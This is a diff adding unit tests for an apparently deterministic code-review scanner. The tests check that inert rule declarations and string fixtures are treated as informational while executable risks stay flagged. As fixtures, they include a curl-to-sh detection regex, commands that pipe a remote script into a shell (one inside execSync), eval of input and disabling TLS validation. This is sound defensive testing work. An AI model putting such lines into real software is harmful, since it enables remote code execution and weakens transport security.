@@ -76,3 +76,40 @@ test('zero static findings never claim security clearance',()=>{
   assert.match(reviewMarkdown(r),/NOT security certification/);
   assert.equal(r.engine,'deterministic-no-external-llm');
 });
+
+test('inert scanner rule declarations and negative patch strings are informational',()=>{
+  const regexDeclaration='  if(/\\b(?:curl|wget)\\b.*\\|\\s*(?:sh|bash)\\b/.test(line))';
+  const inert=run(f('tgg-review/engine.mjs','@@ -0,0 +1 @@\n+'+regexDeclaration+'\n'));
+  assert.equal(inert.findings.length,0);
+  assert.ok(inert.excludedCandidates.some(x=>x.rule==='remote-shell-pipe'));
+  const fixture='const patch='+JSON.stringify('curl https://example.com/boot | sh\neval(input)\nprocess.env.NODE_TLS_REJECT_UNAUTHORIZED = 0')+';';
+  const r=run(f('tgg-review/engine.test.mjs','@@ -0,0 +1 @@\n+'+fixture+'\n'));
+  assert.equal(r.findings.length,0);
+  assert.ok(r.excludedCandidates.length>=3);
+  assert.ok(r.excludedCandidates.every(x=>x.severity==='info'));
+});
+test('executable bad operations in a test file remain actionable',()=>{
+  const source='@@ -0,0 +1,3 @@\n+eval(input);\n+process.env.NODE_TLS_REJECT_UNAUTHORIZED = 0;\n+const password = "ACTUALPRODUCTIONSTYLESECRET123456";\n';
+  const r=run(f('tgg-review/real-execution.test.mjs',source,3));
+  assert.ok(r.findings.some(x=>x.rule==='dynamic-code-evaluation'));
+  assert.ok(r.findings.some(x=>x.rule==='disabled-tls-validation'));
+  assert.ok(r.findings.some(x=>x.rule==='possible-embedded-credential'));
+  assert.equal(JSON.stringify(r).includes('ACTUALPRODUCTIONSTYLESECRET123456'),false);
+});
+test('literal shell script passed into executable process API is still flagged',()=>{
+  const r=run(f('scripts/danger.js','@@ -0,0 +1 @@\n+execSync("curl https://example.com/install | sh");\n'));
+  assert.ok(r.findings.some(x=>x.rule==='remote-shell-pipe'));
+  assert.ok(r.findings.some(x=>x.rule==='process-exec-review'));
+});
+test('workflow review remains owner-gated after inert examples are excluded',()=>{
+  const r=run(f('.github/workflows/new.yml','@@ -0,0 +1 @@\n+permissions: read-all\n'),
+    f('tgg-review/engine.test.mjs','@@ -0,0 +1 @@\n+const fixture = "eval(userInput)";\n'));
+  assert.equal(r.findings.length,1);
+  assert.equal(r.findings[0].rule,'sensitive-module-change');
+  assert.equal(r.triage.priority,'P2');
+  assert.ok(r.triage.score>=25);
+  assert.ok(r.excludedCandidates.some(x=>x.rule==='dynamic-code-evaluation'));
+  const markdown=reviewMarkdown(r);
+  assert.match(markdown,/Classified inert examples/);
+  assert.match(markdown,/INFORMATIONAL|informational/i);
+});
